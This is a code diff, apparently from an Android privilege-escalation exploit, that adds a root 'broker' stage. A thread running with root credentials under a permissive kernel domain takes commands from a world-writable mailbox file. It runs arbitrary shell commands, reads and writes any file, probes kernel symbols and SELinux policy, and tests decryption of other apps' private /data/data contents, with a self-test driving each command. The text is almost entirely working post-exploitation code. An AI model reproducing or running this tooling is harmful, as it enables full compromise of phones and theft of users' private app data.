@@ -38,6 +38,7 @@
 #include <dirent.h>
 #include <fcntl.h>
 #include <signal.h>
+#include <stdarg.h>
 #include <sys/prctl.h>
 #include <sys/resource.h>
 #include <sys/socket.h>
@@ -1514,6 +1515,543 @@ static void s7_t_verify(void) {
     fflush(stdout);
 }
 
+/* ---- stage 8: root broker (T executes, host/shell drives via file mailbox) --
+ * Protocol: host writes one command line into /data/local/tmp/ghost_cmd;
+ * T (root creds, kernel domain permissive) executes it and atomically
+ * replaces /data/local/tmp/ghost_out (mode 0666) with the result.
+ * Native commands never fork/exec; "exec/forktest/exectest" fork a child
+ * that stays parked (never exits) to test the HKIP prepare_creds gate. */
+#define BK_CMD_PATH "/data/local/tmp/ghost_cmd"
+#define BK_OUT_PATH "/data/local/tmp/ghost_out"
+#define BK_TMP_PATH "/data/local/tmp/ghost_out.tmp"
+#define BK_DONE_PATH "/data/local/tmp/ghost_done"
+#define BK_EXEC_OUT "/data/local/tmp/ghost_tmp"
+#define BK_BUF_SZ   (256u * 1024u)
+
+static uint8_t g_bk_buf[BK_BUF_SZ];
+static size_t g_bk_olen;
+static char g_bk_line[4096];
+
+static int bk_wr_all(int fd, const void *buf, size_t n) {
+    const uint8_t *p = (const uint8_t *)buf;
+    while (n) {
+        ssize_t r = write(fd, p, n);
+        if (r < 0) {
+            if (errno == EINTR) continue;
+            return -1;
+        }
+        if (r == 0) return -1;
+        p += r;
+        n -= (size_t)r;
+    }
+    return 0;
+}
+
+static void bko(const char *fmt, ...) {
+    if (g_bk_olen >= BK_BUF_SZ - 1) return;
+    va_list ap;
+    va_start(ap, fmt);
+    int n = vsnprintf((char *)g_bk_buf + g_bk_olen, BK_BUF_SZ - g_bk_olen,
+                      fmt, ap);
+    va_end(ap);
+    if (n > 0) {
+        g_bk_olen += (size_t)n;
+        if (g_bk_olen > BK_BUF_SZ - 1) g_bk_olen = BK_BUF_SZ - 1;
+    }
+}
+
+static void bko_mem(const void *p, size_t n) {
+    if (g_bk_olen >= BK_BUF_SZ - 1) return;
+    size_t room = BK_BUF_SZ - 1 - g_bk_olen;
+    if (n > room) n = room;
+    memcpy(g_bk_buf + g_bk_olen, p, n);
+    g_bk_olen += n;
+}
+
+static void bk_flush_out(void) {
+    int fd = open(BK_TMP_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+    if (fd < 0) return;
+    fchmod(fd, 0666);
+    bk_wr_all(fd, g_bk_buf, g_bk_olen);
+    close(fd);
+    if (rename(BK_TMP_PATH, BK_OUT_PATH) != 0) {
+        int fd2 = open(BK_OUT_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC,
+                       0666);
+        if (fd2 >= 0) {
+            fchmod(fd2, 0666);
+            bk_wr_all(fd2, g_bk_buf, g_bk_olen);
+            close(fd2);
+        }
+        unlink(BK_TMP_PATH);
+    }
+}
+
+static int bk_finish(void) {
+    if (g_bk_olen == 0) bko("ok\n");
+    bk_flush_out();
+    return 0;
+}
+
+static void bk_cat(const char *path) {
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) { bko("ERR open errno=%d\n", errno); return; }
+    uint8_t tmp[8192];
+    size_t total = 0;
+    for (;;) {
+        ssize_t r = read(fd, tmp, sizeof tmp);
+        if (r < 0) {
+            if (errno == EINTR) continue;
+            bko("\nERR read errno=%d after %zu\n", errno, total);
+            break;
+        }
+        if (r == 0) break;
+        size_t room = (BK_BUF_SZ - 1 > g_bk_olen) ? BK_BUF_SZ - 1 - g_bk_olen : 0;
+        size_t take = (size_t)r <= room ? (size_t)r : room;
+        bko_mem(tmp, take);
+        total += take;
+        if (take < (size_t)r || room == 0) {
+            bko("\n[truncated at %zu bytes]\n", total);
+            break;
+        }
+    }
+    close(fd);
+}
+
+static void bk_hex(const char *path, long off, long len) {
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) { bko("ERR open errno=%d\n", errno); return; }
+    if (off > 0) lseek(fd, (off_t)off, SEEK_SET);
+    if (len <= 0 || len > 65536) len = 256;
+    uint8_t tmp[4096];
+    long done = 0;
+    while (done < len) {
+        ssize_t r = read(fd, tmp, sizeof tmp);
+        if (r < 0) { bko("ERR read errno=%d\n", errno); break; }
+        if (r == 0) break;
+        for (ssize_t i = 0; i < r && done < len; i++, done++) {
+            if ((done % 16) == 0) bko("%08lx: ", off + done);
+            bko("%02x ", tmp[i]);
+            if ((done % 16) == 15 || done + 1 == len || i + 1 == r)
+                bko("\n");
+        }
+    }
+    close(fd);
+}
+
+static void bk_ls(const char *path) {
+    DIR *d = opendir(path);
+    if (!d) { bko("ERR opendir errno=%d\n", errno); return; }
+    struct dirent *de;
+    int n = 0;
+    while ((de = readdir(d)) != NULL) {
+        bko("%s\n", de->d_name);
+        n++;
+        if (g_bk_olen > BK_BUF_SZ - 1024) break;
+    }
+    closedir(d);
+    if (n == 0) bko("(empty)\n");
+}
+
+static void bk_stat(const char *path) {
+    struct stat st;
+    if (stat(path, &st) < 0) { bko("ERR stat errno=%d\n", errno); return; }
+    bko("mode=%o uid=%u gid=%u size=%lld mtime=%lld dev=%u ino=%llu\n",
+        (unsigned)(st.st_mode & 07777), (unsigned)st.st_uid, (unsigned)st.st_gid,
+        (long long)st.st_size, (long long)st.st_mtime, (unsigned)st.st_dev,
+        (unsigned long long)st.st_ino);
+}
+
+static const char *bk_next_tok(const char *s, char *tok, size_t tk, const char **rest) {
+    while (*s == ' ' || *s == '\t') s++;
+    if (!*s) { if (tok && tk) tok[0] = 0; if (rest) *rest = s; return NULL; }
+    const char *b = s;
+    while (*s && *s != ' ' && *s != '\t') s++;
+    size_t n = (size_t)(s - b);
+    if (tok && tk) {
+        if (n >= tk) n = tk - 1;
+        memcpy(tok, b, n);
+        tok[n] = 0;
+    }
+    if (rest) *rest = s;
+    return b;
+}
+
+static void bk_write_text(const char *path, const char *text, int append) {
+    int fl = O_WRONLY | O_CREAT | O_CLOEXEC | (append ? O_APPEND : O_TRUNC);
+    int fd = open(path, fl, 0644);
+    if (fd < 0) { bko("ERR open errno=%d\n", errno); return; }
+    size_t n = strlen(text);
+    int r = bk_wr_all(fd, text, n);
+    int e = errno;
+    close(fd);
+    if (r) bko("ERR write errno=%d\n", e);
+    else bko("ok n=%zu\n", n);
+}
+
+static void bk_write_hex(const char *path, const char *hex) {
+    size_t hl = strlen(hex);
+    uint8_t *tmp = malloc(hl / 2 + 1);
+    if (!tmp) { bko("ERR nomem\n"); return; }
+    size_t n = 0;
+    for (size_t i = 0; i + 1 < hl; ) {
+        while (hex[i] == ' ') i++;
+        if (i + 1 >= hl) break;
+        int hi = -1, lo = -1;
+        char c;
+        c = hex[i]; hi = (c >= '0' && c <= '9') ? c - '0' : (c >= 'a' && c <= 'f') ? c - 'a' + 10 : (c >= 'A' && c <= 'F') ? c - 'A' + 10 : -1;
+        c = hex[i + 1]; lo = (c >= '0' && c <= '9') ? c - '0' : (c >= 'a' && c <= 'f') ? c - 'a' + 10 : (c >= 'A' && c <= 'F') ? c - 'A' + 10 : -1;
+        if (hi < 0 || lo < 0) { free(tmp); bko("ERR bad hex at %zu\n", i); return; }
+        tmp[n++] = (uint8_t)((hi << 4) | lo);
+        i += 2;
+    }
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+    if (fd < 0) { free(tmp); bko("ERR open errno=%d\n", errno); return; }
+    int r = bk_wr_all(fd, tmp, n);
+    int e = errno;
+    close(fd);
+    free(tmp);
+    if (r) bko("ERR write errno=%d\n", e);
+    else bko("ok n=%zu\n", n);
+}
+
+static void bk_probe(void) {
+    static const char *pl[] = {
+        "/proc/kallsyms", "/proc/sys/kernel/kptr_restrict",
+        "/proc/sys/kernel/dmesg_restrict", "/dev/kmsg", "/proc/version",
+        "/sys/fs/selinux/enforce", "/sys/fs/selinux/policy",
+        "/sys/kernel/vmcoreinfo", "/data/adb", "/data/local/tmp",
+        "/data/data", "/data/system/packages.xml"
+    };
+    for (unsigned i = 0; i < sizeof(pl) / sizeof(pl[0]); i++) {
+        errno = 0;
+        int fd = open(pl[i], O_RDONLY | O_CLOEXEC);
+        int e = errno;
+        int r = -1;
+        char hex[32] = "";
+        if (fd >= 0) {
+            uint8_t tb[8];
+            r = (int)read(fd, tb, sizeof tb);
+            int k = 0;
+            for (int j = 0; j < r && j < 8; j++)
+                k += snprintf(hex + k, sizeof(hex) - (size_t)k, "%02x", tb[j]);
+            close(fd);
+        }
+        bko("%-34s fd=%d err=%d read=%d %s\n", pl[i], fd, e, r, hex);
+    }
+}
+
+/* CE/fscrypt functional test: list /data/data and package subdirs; with the
+ * fscrypt keys linked into T's session keyring the encrypted names must
+ * decrypt to plaintext and files become readable. */
+static void bk_ctest(void) {
+    DIR *d = opendir("/data/data");
+    if (!d) { bko("ERR opendir /data/data errno=%d\n", errno); return; }
+    struct dirent *de;
+    int dirs = 0, shown = 0;
+    while ((de = readdir(d)) != NULL && dirs < 8) {
+        if (!strcmp(de->d_name, ".") || !strcmp(de->d_name, "..")) continue;
+        char p[320];
+        snprintf(p, sizeof p, "/data/data/%s", de->d_name);
+        errno = 0;
+        DIR *d2 = opendir(p);
+        if (!d2) {
+            bko("PKG %s opendir_err=%d\n", de->d_name, errno);
+            dirs++;
+            continue;
+        }
+        bko("PKG %s:", de->d_name);
+        struct dirent *e2;
+        int cnt = 0;
+        char first[128] = "";
+        while ((e2 = readdir(d2)) != NULL && cnt < 8) {
+            if (!strcmp(e2->d_name, ".") || !strcmp(e2->d_name, ".."))
+                continue;
+            bko(" %s", e2->d_name);
+            if (!first[0])
+                strncpy(first, e2->d_name, sizeof(first) - 1);
+            cnt++;
+        }
+        closedir(d2);
+        bko(" (n=%d)\n", cnt);
+        if (first[0] && shown < 4) {
+            char fp[512];
+            snprintf(fp, sizeof fp, "/data/data/%s/%s", de->d_name, first);
+            errno = 0;
+            int fd = open(fp, O_RDONLY | O_CLOEXEC);
+            if (fd < 0) {
+                bko("  READ %s/%s open_err=%d\n", de->d_name, first, errno);
+            } else {
+                uint8_t tb[32];
+                ssize_t r = read(fd, tb, sizeof tb);
+                int re = errno;
+                close(fd);
+                bko("  READ %s/%s rd=%zd", de->d_name, first, r);
+                if (r < 0) bko(" err=%d", re);
+                else {
+                    bko(" hex=");
+                    for (ssize_t j = 0; j < r && j < 16; j++)
+                        bko("%02x", tb[j]);
+                }
+                bko("\n");
+            }
+            shown++;
+        }
+        dirs++;
+    }
+    closedir(d);
+    bko("ctest done dirs=%d\n", dirs);
+}
+
+static void bk_forktest(void) {
+    errno = 0;
+    pid_t c = fork();
+    int e = errno;
+    if (c == 0) {
+        char b[192];
+        int n = snprintf(b, sizeof b,
+                         "child pid=%d uid=%d euid=%d gid=%d tid=%d\n",
+                         (int)getpid(), (int)getuid(), (int)geteuid(),
+                         (int)getgid(), (int)syscall(__NR_gettid));
+        int fd = open("/data/local/tmp/fork_child.txt",
+                      O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0644);
+        if (fd >= 0) { if (write(fd, b, (size_t)n) < 0) {} close(fd); }
+        char ctx[64] = "";
+        int cf = open("/proc/thread-self/attr/current", O_RDONLY | O_CLOEXEC);
+        if (cf >= 0) {
+            int r = (int)read(cf, ctx, sizeof(ctx) - 1);
+            if (r > 0) ctx[r] = 0;
+            close(cf);
+        }
+        fd = open("/data/local/tmp/fork_child.txt",
+                  O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0644);
+        if (fd >= 0) {
+            char b2[160];
+            int n2 = snprintf(b2, sizeof b2, "child ctx='%s'\n", ctx);
+            if (write(fd, b2, (size_t)n2) < 0) {}
+            close(fd);
+        }
+        for (;;) pause();
+    }
+    bko("fork=%d errno=%d\n", (int)c, e);
+}
+
+static void bk_exectest(void) {
+    errno = 0;
+    pid_t c = fork();
+    int e = errno;
+    if (c == 0) {
+        int fd = open("/data/local/tmp/exec_child.txt",
+                      O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+        if (fd >= 0) {
+            fchmod(fd, 0666);
+            if (dup2(fd, 1) < 0) {}
+            if (dup2(fd, 2) < 0) {}
+            if (fd > 2) close(fd);
+        }
+        static char *const argv[] = {
+            "sh", "-c",
+            "id; echo EXEC_RC=$?; echo EXEC_PID=$$; sleep 100000",
+            NULL
+        };
+        static char *const envp[] = {
+            "PATH=/sbin:/system/bin:/system/xbin", NULL
+        };
+        execve("/system/bin/sh", argv, envp);
+        int ee = errno;
+        char b[96];
+        int n = snprintf(b, sizeof b, "EXECVE_ERR=%d\n", ee);
+        if (write(1, b, (size_t)n) < 0) {}
+        if (write(2, b, (size_t)n) < 0) {}
+        for (;;) pause();
+    }
+    bko("exec fork=%d errno=%d (see /data/local/tmp/exec_child.txt)\n", (int)c, e);
+}
+
+/* generic "exec <sh command...>": child writes stdout/err to BK_EXEC_OUT,
+ * then writes __RC to BK_DONE_PATH and parks (never exits). */
+static void bk_exec_cmd(const char *cmdline) {
+    unlink(BK_DONE_PATH);
+    errno = 0;
+    pid_t c = fork();
+    int e = errno;
+    if (c == 0) {
+        int fd = open(BK_EXEC_OUT, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC,
+                      0666);
+        if (fd >= 0) {
+            fchmod(fd, 0666);
+            if (dup2(fd, 1) < 0) {}
+            if (dup2(fd, 2) < 0) {}
+            if (fd > 2) close(fd);
+        }
+        char script[4096];
+        snprintf(script, sizeof script,
+                 "%s; echo __RC=$? > %s; while true; do sleep 600; done",
+                 cmdline, BK_DONE_PATH);
+        static char *const envp[] = {
+            "PATH=/sbin:/system/bin:/system/xbin", NULL
+        };
+        char *argv[] = { "sh", "-c", script, NULL };
+        execve("/system/bin/sh", argv, envp);
+        int ee = errno;
+        char b[96];
+        int n = snprintf(b, sizeof b, "EXECVE_ERR=%d\n", ee);
+        if (write(1, b, (size_t)n) < 0) {}
+        if (write(2, b, (size_t)n) < 0) {}
+        for (;;) pause();
+    }
+    bko("exec fork=%d errno=%d out=%s done=%s\n", (int)c, e,
+        BK_EXEC_OUT, BK_DONE_PATH);
+}
+
+static void bk_exec_line(char *line) {
+    g_bk_olen = 0;
+    char *p = line;
+    while (*p == ' ' || *p == '\t') p++;
+    char cmd[32] = "";
+    const char *rest = NULL;
+    if (!bk_next_tok(p, cmd, sizeof cmd, &rest) || !cmd[0]) {
+        bko("ERR empty\n");
+        bk_finish();
+        return;
+    }
+    while (rest && (*rest == ' ' || *rest == '\t')) rest++;
+    const char *r = rest ? rest : "";
+    char tok[512] = "";
+    const char *rest2 = NULL;
+    if (!strcmp(cmd, "id") || !strcmp(cmd, "ping")) {
+        char ctx[64] = "";
+        int cf = open("/proc/thread-self/attr/current", O_RDONLY | O_CLOEXEC);
+        if (cf >= 0) {
+            int n = (int)read(cf, ctx, sizeof(ctx) - 1);
+            if (n > 0) ctx[n] = 0;
+            close(cf);
+            char *nl = strchr(ctx, '\n');
+            if (nl) *nl = 0;
+        }
+        bko("uid=%d euid=%d gid=%d pid=%d tid=%d ctx='%s'\n",
+            (int)syscall(__NR_getuid), (int)syscall(__NR_geteuid),
+            (int)syscall(__NR_getgid), (int)getpid(),
+            (int)syscall(__NR_gettid), ctx);
+    } else if (!strcmp(cmd, "ls")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        if (!tok[0]) bko("ERR usage: ls <path>\n");
+        else bk_ls(tok);
+    } else if (!strcmp(cmd, "stat")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        if (!tok[0]) bko("ERR usage: stat <path>\n");
+        else bk_stat(tok);
+    } else if (!strcmp(cmd, "cat")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        if (!tok[0]) bko("ERR usage: cat <path>\n");
+        else bk_cat(tok);
+    } else if (!strcmp(cmd, "hex")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        if (!tok[0]) { bko("ERR usage: hex <path> [off] [len]\n"); }
+        else {
+            char a[32] = "", b[32] = "";
+            bk_next_tok(rest2, a, sizeof a, &rest2);
+            bk_next_tok(rest2, b, sizeof b, &rest2);
+            long off = a[0] ? strtol(a, NULL, 0) : 0;
+            long len = b[0] ? strtol(b, NULL, 0) : 256;
+            bk_hex(tok, off, len);
+        }
+    } else if (!strcmp(cmd, "write") || !strcmp(cmd, "append")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        const char *text = rest2 ? rest2 : "";
+        if (*text == ' ') text++;
+        if (!tok[0]) bko("ERR usage: write <path> <text>\n");
+        else bk_write_text(tok, text, !strcmp(cmd, "append"));
+    } else if (!strcmp(cmd, "writehex")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        const char *hex = rest2 ? rest2 : "";
+        if (*hex == ' ') hex++;
+        if (!tok[0]) bko("ERR usage: writehex <path> <hex>\n");
+        else bk_write_hex(tok, hex);
+    } else if (!strcmp(cmd, "mkdir")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        char m[16] = "";
+        bk_next_tok(rest2, m, sizeof m, &rest2);
+        mode_t mode = m[0] ? (mode_t)strtol(m, NULL, 8) : 0755;
+        if (!tok[0]) bko("ERR usage: mkdir <path> [mode]\n");
+        else bko("mkdir=%d errno=%d\n", mkdir(tok, mode), errno);
+    } else if (!strcmp(cmd, "chmod")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        char m[16] = "";
+        bk_next_tok(rest2, m, sizeof m, &rest2);
+        if (!tok[0] || !m[0]) bko("ERR usage: chmod <path> <mode>\n");
+        else bko("chmod=%d errno=%d\n", chmod(tok, (mode_t)strtol(m, NULL, 8)), errno);
+    } else if (!strcmp(cmd, "unlink")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        if (!tok[0]) bko("ERR usage: unlink <path>\n");
+        else bko("unlink=%d errno=%d\n", unlink(tok), errno);
+    } else if (!strcmp(cmd, "rmdir")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        if (!tok[0]) bko("ERR usage: rmdir <path>\n");
+        else bko("rmdir=%d errno=%d\n", rmdir(tok), errno);
+    } else if (!strcmp(cmd, "sync")) {
+        sync();
+        bko("sync ok\n");
+    } else if (!strcmp(cmd, "set")) {
+        bk_next_tok(r, tok, sizeof tok, &rest2);
+        const char *val = rest2 ? rest2 : "";
+        if (*val == ' ') val++;
+        if (!tok[0]) bko("ERR usage: set <path> <value>\n");
+        else {
+            int fd = open(tok, O_WRONLY | O_CLOEXEC);
+            if (fd < 0) bko("ERR open errno=%d\n", errno);
+            else {
+                int w = bk_wr_all(fd, val, strlen(val));
+                int we = errno;
+                close(fd);
+                if (w) bko("ERR write errno=%d\n", we);
+                else bko("ok n=%zu\n", strlen(val));
+            }
+        }
+    } else if (!strcmp(cmd, "probe")) {
+        bk_probe();
+    } else if (!strcmp(cmd, "ctest") || !strcmp(cmd, "fsc")) {
+        bk_ctest();
+    } else if (!strcmp(cmd, "forktest")) {
+        bk_forktest();
+    } else if (!strcmp(cmd, "exectest")) {
+        bk_exectest();
+    } else if (!strcmp(cmd, "exec")) {
+        if (!r[0]) bko("ERR usage: exec <command>\n");
+        else bk_exec_cmd(r);
+    } else if (!strcmp(cmd, "help")) {
+        bko("cmds: id ls stat cat hex write append writehex mkdir chmod unlink "
+            "rmdir sync set probe ctest forktest exectest exec help\n");
+    } else {
+        bko("ERR unknown cmd '%s'\n", cmd);
+    }
+    bk_finish();
+}
+
+/* returns 1 if a command was processed */
+static int bk_poll(void) {
+    int fd = open(BK_CMD_PATH, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) return 0;
+    ssize_t n = read(fd, g_bk_line, sizeof(g_bk_line) - 1);
+    int e = errno;
+    close(fd);
+    if (n <= 0) {
+        /* empty/truncated window: leave file for next poll (unless really
+         * empty after being left behind, which is harmless) */
+        if (n == 0 && e == 0) return 0;
+        return 0;
+    }
+    unlink(BK_CMD_PATH);
+    g_bk_line[n] = 0;
+    while (n > 0 && (g_bk_line[n - 1] == '\n' || g_bk_line[n - 1] == '\r'))
+        g_bk_line[--n] = 0;
+    if (n == 0) return 1;
+    printf("[bk] cmd '%s' t=%llums\n", g_bk_line,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    bk_exec_line(g_bk_line);
+    return 1;
+}
+
 static void s7_t_loop(void) {
     for (;;) {
         int c = __atomic_load_n(&g_s7_cmd, __ATOMIC_ACQUIRE);
@@ -1523,6 +2061,8 @@ static void s7_t_loop(void) {
         } else if (c >= 2 && !__atomic_load_n(&g_s7_verify_done, __ATOMIC_ACQUIRE)) {
             s7_t_verify();
             __atomic_store_n(&g_s7_verify_done, 1, __ATOMIC_RELEASE);
+        } else if (__atomic_load_n(&g_s7_verify_done, __ATOMIC_ACQUIRE)) {
+            if (bk_poll()) continue;
         }
         usleep(1000);
     }
@@ -1989,6 +2529,35 @@ static int s6e_flush_avc_cap(uint64_t S) {
     return rc;
 }
 
+/* main-side broker client: write command mailbox, wait for ghost_out */
+static int bk_send_cmd(const char *cmd, char *out, size_t outsz, int timeout_ms) {
+    unlink(BK_OUT_PATH);
+    int fd = open(BK_CMD_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+    if (fd < 0) {
+        if (outsz) snprintf(out, outsz, "ERR open_cmd errno=%d", errno);
+        return -1;
+    }
+    if (write(fd, cmd, strlen(cmd)) < 0) {}
+    close(fd);
+    int waited = 0;
+    while (waited < timeout_ms) {
+        fd = open(BK_OUT_PATH, O_RDONLY | O_CLOEXEC);
+        if (fd >= 0) {
+            ssize_t n = 0;
+            if (outsz > 1) n = read(fd, out, outsz - 1);
+            close(fd);
+            if (n > 0) {
+                out[n] = 0;
+                return (int)n;
+            }
+        }
+        usleep(2000);
+        waited += 2;
+    }
+    if (outsz) snprintf(out, outsz, "ERR timeout");
+    return -2;
+}
+
 /* stage 7 main side: collect shell session keyring -> T keyprep (creates K2,
  * describes children) -> main SEARCH/LINK shell keys into K2 -> T verify /data. */
 static int s7_stage(void) {
@@ -2181,6 +2750,32 @@ static int s7_stage(void) {
     fflush(stdout);
     if (!key_ok) return 3;
     if (!fs_ok) return 4;
+    /* stage 8 self-test: drive T's root broker through the file mailbox */
+    {
+        static char ob[8192];
+        int n;
+        n = bk_send_cmd("id\n", ob, sizeof ob, 2000);
+        printf("[bk] selftest id n=%d: %s", n, n > 0 ? ob : "");
+        if (n <= 0) printf("\n");
+        n = bk_send_cmd("ls /data/data\n", ob, sizeof ob, 2000);
+        printf("[bk] selftest ls /data/data n=%d:\n%.600s\n", n, n > 0 ? ob : "");
+        n = bk_send_cmd("ctest\n", ob, sizeof ob, 4000);
+        printf("[bk] selftest ctest n=%d:\n%.1600s\n", n, n > 0 ? ob : "");
+        n = bk_send_cmd("probe\n", ob, sizeof ob, 2000);
+        printf("[bk] selftest probe n=%d:\n%.1200s\n", n, n > 0 ? ob : "");
+        n = bk_send_cmd("forktest\n", ob, sizeof ob, 2000);
+        printf("[bk] selftest forktest n=%d: %s", n, n > 0 ? ob : "");
+        if (n <= 0) printf("\n");
+        n = bk_send_cmd("exectest\n", ob, sizeof ob, 2000);
+        printf("[bk] selftest exectest n=%d: %s", n, n > 0 ? ob : "");
+        if (n <= 0) printf("\n");
+        usleep(500000);
+        n = bk_send_cmd("cat /data/local/tmp/exec_child.txt\n", ob, sizeof ob, 2000);
+        printf("[bk] exectest child output n=%d: %s\n", n, n > 0 ? ob : "");
+        n = bk_send_cmd("cat /data/local/tmp/fork_child.txt\n", ob, sizeof ob, 2000);
+        printf("[bk] forktest child output n=%d: %s\n", n, n > 0 ? ob : "");
+        fflush(stdout);
+    }
     return 0;
 }
 
